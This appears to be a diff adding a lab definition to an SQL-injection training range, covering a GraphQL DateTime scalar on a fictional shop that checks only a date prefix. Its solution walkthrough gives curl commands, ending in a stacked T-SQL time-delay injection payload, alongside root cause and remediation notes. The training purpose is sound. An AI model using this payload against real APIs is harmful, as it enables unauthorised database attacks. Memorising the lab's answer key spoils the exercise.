@@ -1,0 +1,100 @@
+# GQL-06 — Order history since a date
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-06
+order: 46
+title: Order history since a date
+category: graphql-api
+technique: time
+api: graphql
+difficulty: Advanced
+engine: mssql
+optional: true
+cwe:
+- CWE-89
+summary: A custom DateTime scalar checks only the start of its value.
+scenario: <code>me { orders(placedAfter:) }</code> filters the customer's orders by a <code>DateTime</code>, a custom scalar.
+  Its parser checks that the value starts like a date and passes the whole string on; the resolver pastes it into a T-SQL
+  query. Nothing in the answer changes whatever the query does.
+objective: Make the order-history query run for at least {threshold} seconds.
+application:
+  feature: graphql.orders_since
+  feature_name: NexaMart Next GraphQL Customer.orders(placedAfter:)
+  route: POST /graphql (me { orders(placedAfter:) })
+  parameter: placedAfter (DateTime custom scalar)
+  query_context: String literal in WHERE o.user_id = n AND o.placed_at >= '…'; T-SQL batch
+  verbose_errors: false
+  entry_point: /graphql
+completion:
+  validator: slow_statement
+  condition: The injected statement ran for at least the configured threshold, measured by the shop.
+  evidence: The shop times the order-history query itself; {threshold} seconds or more completes the lab.
+prerequisites:
+- 'Start the optional SQL Server profile: <code>COMPOSE_PROFILES=mssql</code> in <code>.env</code>, then <code>./nexamart
+  up</code>.'
+- curl, or the shop's query explorer at <code>/next/explorer</code>.
+- MSS-02 helps.
+learning_objectives:
+- Probe a custom scalar to learn what its parser really accepts.
+- Use stacked T-SQL statements and <code>WAITFOR DELAY</code>.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+hints:
+- 'Sign in as <code>casey.morgan</code>. Compare <code>placedAfter: "yesterday"</code> with <code>"2024-01-01 nonsense"</code>.'
+- The scalar accepts anything that starts with <code>YYYY-MM-DD</code>.
+- 'SQL Server runs a batch: end the statement with <code>;</code> and add <code>WAITFOR DELAY ''0:0:6''</code>.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Sign in as <code>casey.morgan</code> in the launched tab and copy the cookie again. A normal filter:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ me { orders(placedAfter: \"2024-01-01T00:00:00\") { orderNumber placedAt } } }"}
+      JSON
+  - text: 'The scalar refuses <code>yesterday</code> with its own message. A value that only starts like a date gets past
+      it and fails later, in the database (an internal error):'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ me { a: orders(placedAfter: \"2024-01-01 nonsense\") { orderNumber } } }"}
+      JSON
+  - text: 'Close the string and stack a delay:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ me { orders(placedAfter: \"2024-01-01'; WAITFOR DELAY '0:0:6'--\") { orderNumber } } }"}
+      JSON
+  - text: The answer arrives about six seconds later. Solved.
+source_to_sink:
+- 'Source: placedAfter (DateTime custom scalar) — sent to POST /graphql (me { orders(placedAfter:) }).'
+- 'Feature: NexaMart Next GraphQL Customer.orders(placedAfter:).'
+- The DateTime scalar's parser only checks that the value starts with YYYY-MM-DD and returns the string unchanged.
+- While this lab runs in vulnerable mode the resolver dispatches to orders_since() in vulnerable/api_graphql.py; otherwise
+  the parameterised orders_since() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE o.user_id = n AND o.placed_at >= ''…'') and
+  executed by Database.raw() on SQL Server 2022, as this lab''s own least-privilege account.'
+- 'Observed: The injected statement ran for at least the configured threshold, measured by the shop.'
+root_cause: A custom scalar is the API's own validation code. This one checked a prefix and returned the original string,
+  and the resolver treated a value of type DateTime as if it were a safe date.
+remediation: 'Make the scalar parse the whole value into a real date-time and pass that object to the driver as a parameter,
+  as orders_since() in repositories/api.py does. Defence in depth: statement timeouts (here <code>LAB_MAX_QUERY_SECONDS</code>)
+  and a least-privilege database account per application.'
+engine_notes: T-SQL accepts several statements in one batch, so <code>'; WAITFOR DELAY '0:0:6'--</code> runs after the SELECT.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the SQL Server 2022 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up,
+    so any shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution
+    viewed) is kept.
+code:
+  vulnerability: NXV-GQL-06
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.orders_since
+  secure: nexamart.storefront.repositories.api.orders_since
+regression_test: tests/test_labs.py::x_gql06
